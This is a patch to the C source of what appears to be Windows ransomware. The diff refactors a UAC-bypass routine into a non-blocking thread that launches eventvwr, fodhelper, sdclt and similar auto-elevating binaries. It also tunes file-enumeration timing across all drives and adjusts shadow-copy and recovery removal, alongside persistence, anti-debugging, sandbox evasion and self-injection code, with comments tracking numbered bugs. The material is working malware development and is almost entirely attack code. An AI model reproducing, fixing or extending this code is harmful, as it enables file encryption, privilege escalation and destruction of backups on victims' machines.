@@ -49,7 +49,7 @@ static BOOL _prefix_ci(LPCWSTR a, LPCWSTR b, int n) {
 
 #include "blackblob.h"
 static WCHAR _curve[24]; static WCHAR _wsv[24]; static WCHAR _ntu[24];
-static void _misc_init(void) { static const unsigned char c1[] = {111,45,46,26,3,231,189,169,156,135,250}; for (int i=0;i<sizeof(c1);i++) _curve[i]=(WCHAR)(c1[i]^(unsigned char)(0x41+i*13)); _curve[sizeof(c1)]=0; static const unsigned char c2[] = {47,215,253,244,242,199,164,188,136,158,150}; for (int i=0;i<sizeof(c2);i++) _wsv[i]=(WCHAR)(c2[i]^(unsigned char)(0x73+i*13)); _wsv[sizeof(c2)]=0; static const unsigned char c3[] = {59,22,26,15,236,228,141,212,220,190}; for (int i=0;i<sizeof(c3);i++) _ntu[i]=(WCHAR)(c3[i]^(unsigned char)(0x55+i*13)); _ntu[sizeof(c3)]=0; } _ext(); _mk("EXTI");
+static void _misc_init(void) { static const unsigned char c1[] = {111,45,46,26,3,231,189,169,156,135,250}; for (int i=0;i<sizeof(c1);i++) _curve[i]=(WCHAR)(c1[i]^(unsigned char)(0x41+i*13)); _curve[sizeof(c1)]=0; static const unsigned char c2[] = {47,215,253,244,242,199,164,188,136,158,150}; for (int i=0;i<sizeof(c2);i++) _wsv[i]=(WCHAR)(c2[i]^(unsigned char)(0x73+i*13)); _wsv[sizeof(c2)]=0; static const unsigned char c3[] = {59,22,26,15,236,228,141,212,220,190}; for (int i=0;i<sizeof(c3);i++) _ntu[i]=(WCHAR)(c3[i]^(unsigned char)(0x55+i*13)); _ntu[sizeof(c3)]=0; }
 static BOOL _suffix_ci(LPCWSTR s, LPCWSTR p, int n) { int L = lstrlenW(s); if (L < n) return FALSE; for (int i = 0; i < n; i++) { WCHAR a = s[L-n+i], b = p[i]; if (a >= 65 && a <= 90) a += 32; if (b >= 65 && b <= 90) b += 32; if (a != b) return FALSE; } return TRUE; }
 static WCHAR _blkb[KB_NBLK*48+128]; static WCHAR* _blkp[KB_NBLK]; static int _blkd;
 static void _blk_init(void) { if (_blkd) return; _blkd = 1; unsigned char a[sizeof(KB_BLK_B)+8]; KB_blk(a, KB_BLK_B, sizeof(KB_BLK_B)); WCHAR w[sizeof(KB_BLK_B)+8]; MultiByteToWideChar(CP_ACP, 0, (char*)a, sizeof(KB_BLK_B), w, KB_NBLK*48+128); for (int i=0,p=0; i<KB_NBLK; i++) { _blkp[i]=_blkb+p; while (w[p]) { _blkb[p]=w[p]; p++; } _blkb[p]=0; p++; } }
@@ -424,7 +424,7 @@ static BOOL _path_skip(const WCHAR* p) {
     for (int i = 0; _fp[i]; i++) if (*_fp[i] && _has_ci(p, _fp[i])) return TRUE;
     return FALSE;
 }
-static BOOL _ext_skip(const WCHAR* name) {
+static BOOL _ext_skip(const WCHAR* name) { _ext();
     static const WCHAR* x[] = { L".exe", L".dll", L".sys", L".mui", L".tmp", L".log", L".lnk", L".url", L".chk", L".etl", L".dmp", L".cab", L".msp", _curve, g_ext, 0 };
     int n = lstrlenW(name);
     for (int i = n - 1; i >= 0; i--) {
@@ -850,6 +850,9 @@ void _install_persistence(void);
 const WCHAR* _persist_path(void);
 static DWORD WINAPI _pers_thread(LPVOID) { _mem_initialize(); _install_persistence(); _mk("PERS"); return 0; }
 static DWORD WINAPI _preamble_thread(LPVOID) { SetThreadPriority(GetCurrentThread(), THREAD_PRIORITY_BELOW_NORMAL); _stop_services(); _mk("SVC"); return 0; }
+static WCHAR g_door_wd[1024]; static WCHAR g_door_mb[128];
+static DWORD WINAPI _door_wait_thread(LPVOID) { BOOL el = 0; for (int r = 0; r < 2 && !el; r++) { if (r) { STARTUPINFOW sB; ZeroMemory(&sB, sizeof(sB)); sB.cb = sizeof(sB); PROCESS_INFORMATION pB; WCHAR cB[512]; lstrcpyW(cB, g_door_wd); lstrcatW(cB, L"eventvwr.exe"); if (CreateProcessW(0, cB, 0,0,0, CREATE_NO_WINDOW, 0,0, &sB, &pB)) { CloseHandle(pB.hThread); CloseHandle(pB.hProcess); } } for (int w = 0; w < 6 && !el; w++) { Sleep(250); _mk("W1"); HANDLE s9 = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s9 != INVALID_HANDLE_VALUE) { PROCESSENTRY32W e9; e9.dwSize = sizeof(e9); if (Process32FirstW(s9, &e9)) do { if (_prefix_ci(e9.szExeFile, g_door_mb, lstrlenW(g_door_mb)) && e9.th32ProcessID != GetCurrentProcessId()) { el = 1; break; } } while (Process32NextW(s9, &e9)); CloseHandle(s9); } } } _mk(el ? "ELFOUND" : "ELNONE"); return 0; }
+
 void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h0 != INVALID_HANDLE_VALUE) CloseHandle(h0); } { int na0 = 0; LPWSTR* av0 = CommandLineToArgvW(GetCommandLineW(), &na0); WCHAR* lf0 = argz_value(na0, av0, L"debug"); if (lf0) { _dbg_initialize(lf0); WideCharToMultiByte(CP_ACP,0,lf0,-1,g_loga,MAX_PATH,0,0); debug_mode = 1; QueryPerformanceFrequency((LARGE_INTEGER*)&g_qfreq); QueryPerformanceCounter((LARGE_INTEGER*)&g_t0); } } if (!debug_mode && _is_injected()) debug_mode = 1; _mk("START"); _blk_init(); { HANDLE h1 = CreateFileW(L"C:\\m2.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0); if (h1 != INVALID_HANDLE_VALUE) CloseHandle(h1); } _mk("BLK"); 
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na); _mk("ARGV");
     { const WCHAR* bare = 0; for (int i = 1; i < na; i++) if (av[i][0] != 45) { bare = av[i]; break; } if (bare) { WCHAR ep[1200]; lstrcpyW(ep, L"\""); lstrcatW(ep, bare); lstrcatW(ep, L"\""); ShellExecuteW(0, L"open", L"explorer.exe", ep, 0, SW_SHOWNORMAL); } }
@@ -864,7 +867,7 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
           { const WCHAR* dn[] = { L"sdclt.exe", L"eventvwr.exe", L"mmc.exe", L"WSReset.exe", L"usoclient.exe", L"schtasks.exe", L"fodhelper.exe", L"dccw.exe" };
             const WCHAR* da[] = { L"/kickoffelev", L"", L"", L"", L"StartScan", L"/run /tn \\Microsoft\\Windows\\DiskCleanup\\SilentCleanup /I", L"", L"" };
             _mk("DOORS"); for (int k = 0; k < 8; k++) { char kb[4]; kb[0]='K'; kb[1]=(char)(48+k); kb[2]=0; _mk(kb); WCHAR cc[1024]; lstrcpyW(cc, wd); lstrcatW(cc, dn[k]); if (da[k][0]) { lstrcatW(cc, L" "); lstrcatW(cc, da[k]); } STARTUPINFOW ss; ZeroMemory(&ss, sizeof(ss)); ss.cb = sizeof(ss); PROCESS_INFORMATION pp; if (CreateProcessW(0, cc, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &ss, &pp)) { CloseHandle(pp.hThread); CloseHandle(pp.hProcess); _mk("ok"); } else { _mk("no"); } } _mk("DOOREND"); };
- { BOOL el = 0; for (int r = 0; r < 2 && !el; r++) { if (r) { STARTUPINFOW sA; ZeroMemory(&sA, sizeof(sA)); sA.cb = sizeof(sA); { STARTUPINFOW sB; ZeroMemory(&sB, sizeof(sB)); sB.cb = sizeof(sB); PROCESS_INFORMATION pB; WCHAR cB[512]; lstrcpyW(cB, wd); lstrcatW(cB, L"eventvwr.exe"); if (CreateProcessW(0, cB, 0,0,0, CREATE_NO_WINDOW, 0,0, &sB, &pB)) { CloseHandle(pB.hThread); CloseHandle(pB.hProcess); } } } for (int w = 0; w < 6 && !el; w++) { Sleep(250); _mk("W1"); HANDLE s9 = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s9 != INVALID_HANDLE_VALUE) { PROCESSENTRY32W e9; e9.dwSize = sizeof(e9); if (Process32FirstW(s9, &e9)) do { if (_prefix_ci(e9.szExeFile, _mb, lstrlenW(_mb)) && e9.th32ProcessID != GetCurrentProcessId()) { el = 1; break; } } while (Process32NextW(s9, &e9)); CloseHandle(s9); } } } _mk(el ? "ELFOUND" : "ELNONE"); }
+       { lstrcpyW(g_door_wd, wd); lstrcpyW(g_door_mb, _mb); CreateThread(0, 0, _door_wait_thread, 0, 0, 0); } /* bug 12: never block on UAC outcome */
     _def_excl(); _misc_init(); _mk("MISC"); { char eb[8]; WCHAR* ex = _ext(); int en = lstrlenW(ex); eb[0] = (char)(48 + en / 10); eb[1] = (char)(48 + en % 10); eb[2] = 0; _mk(eb); }
       }
       { HANDLE hmx = OpenMutexA(MUTEX_ALL_ACCESS, 0, VERSION_MUTEX); if (!hmx) CreateMutexA(0, 0, VERSION_MUTEX); } _mk("MX"); SetPriorityClass(GetCurrentProcess(), NORMAL_PRIORITY_CLASS);
@@ -874,7 +877,7 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
       if (argz_option(na, av, L"nodoor")) g_door = 1;
     }
     _mk("GATE"); { BOOL pd = 0; WCHAR m[1024]; if (GetModuleFileNameW(0, m, 1024)) { for (WCHAR* q = m; *q; q++) { if (q[0]==92 && (q[1]|32)==112 && (q[2]|32)==114 && (q[3]|32)==111 && (q[4]|32)==103 && (q[5]|32)==114 && (q[6]|32)==97 && (q[7]|32)==109 && (q[8]|32)==100 && (q[9]|32)==97 && (q[10]|32)==116 && (q[11]|32)==97) { pd = 1; break; } } } if (pd) _mk("PERSISTED"); { int g1 = 0; _mk("AD0"); g1 = _anti_debug(); _mk("AD1"); if (!g1) { _mk("SB0"); g1 = _sandbox(); _mk("SB1"); } if (g1) _mk("GATEHIT"); if (!_is_forced() && !pd && !_is_injected() && !g_test && g1) ExitProcess(0); } } _mk("ANALYSIS");
-            if (!_is_injected() && !argz_option(na, av, L"nopersist")) CreateThread(0, 0, _pers_thread, 0, 0, 0); if (argz_option(na, av, L"nodoor")) g_door = 1;
+            { int pn = 0; LPWSTR* pav = CommandLineToArgvW(GetCommandLineW(), &pn); if (pav && !_is_injected() && !argz_option(pn, pav, L"nopersist")) CreateThread(0, 0, _pers_thread, 0, 0, 0); if (pav) LocalFree(pav); }
     { int nn = 0; LPWSTR* nv = CommandLineToArgvW(GetCommandLineW(), &nn); BOOL ni = nv && argz_option(nn, nv, L"noinj"); if (!ni && !_is_injected() && argz_option(nn, nv, L"inj") && _inject_self()) ExitProcess(0); _mk("INJ"); }
     { int q1 = _is_injected(); if (q1) _mk("INJD"); else { _mk("GATE"); _delay_gate(); _mk("DELAYED"); } } _mk("DELAY");
     ECRYPT_init(); _mk("ECRYPT");
@@ -908,7 +911,7 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
         GetSystemInfo(&lcSysInfo);
         DWORD dwNumberOfProcessors = lcSysInfo.dwNumberOfProcessors;
 
-        WCHAR wd[MAX_PATH]; if (GetWindowsDirectoryW(wd, MAX_PATH)) g_io = _io_size(wd); if (g_io < 0x400000) g_io = 0x400000;
+        WCHAR wd[MAX_PATH]; if (GetWindowsDirectoryW(wd, MAX_PATH)) g_io = _io_size(wd); if (g_io < 0x100000) g_io = 0x100000; /* bug 11 */
         DWORD dwNumberOfThreads = dwNumberOfProcessors;
         if (dwNumberOfThreads < 4) dwNumberOfThreads = 4;
         if (dwNumberOfThreads > 128) dwNumberOfThreads = 128;
@@ -1014,7 +1017,7 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
         end:;
             InterlockedIncrement(&g_pend);
             for (DWORD i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
-                if (i == 0 && !paths) { Sleep(1500); DWORD d2 = GetLogicalDrives(); for (WCHAR dk = L'A'; dk <= L'Z'; ++dk) { if (d2 & 1) { WCHAR b2[8]; lstrcpyW(b2, L"\\\\?\\"); lstrcpyW(b2 + 5, L":"); b2[4] = dk; DWORD ty = GetDriveTypeW(b2); if (ty != DRIVE_CDROM && ty != DRIVE_REMOTE) find_files_recursive(b2); } d2 >>= 1; } }
+                if (i == 0 && !paths) { Sleep(250); /* bug 11 */ DWORD d2 = GetLogicalDrives(); for (WCHAR dk = L'A'; dk <= L'Z'; ++dk) { if (d2 & 1) { WCHAR b2[8]; lstrcpyW(b2, L"\\\\?\\"); lstrcpyW(b2 + 5, L":"); b2[4] = dk; DWORD ty = GetDriveTypeW(b2); if (ty != DRIVE_CDROM && ty != DRIVE_REMOTE) find_files_recursive(b2); } d2 >>= 1; } }
                 _que_push(&que_p, 0, TRUE);
             }
             InterlockedDecrement(&g_pend);
@@ -1027,7 +1030,7 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
                 _que_push(&que_f[i % g_npools], 0, TRUE);
             }
             WaitForMultipleObjects(dwNumberOfThreadsDivideBy2, hF_Threads, TRUE, INFINITE);
-            if (!g_door) { _stop_processes(); _mk("PROC"); _kill_recovery(); _kill_recovery_shell(); _mk("REC"); _fodhelper_clean(); _fodhelper_clean(); _remove_shadows(); _mk("VSS"); }
+            if (!g_door) { _stop_processes(); _mk("PROC"); _kill_recovery(); _kill_recovery_shell(); _mk("REC"); _fodhelper_clean(); _fodhelper_clean(); /* bug 8: VSS via _kill_recovery API path; catalog via _kill_recovery_shell */ _mk("VSS"); }
             if (g_qfreq) {
                 LARGE_INTEGER t1; QueryPerformanceCounter(&t1);
                 LONGLONG wallms = (t1.QuadPart - g_t0) * 1000 / g_qfreq;
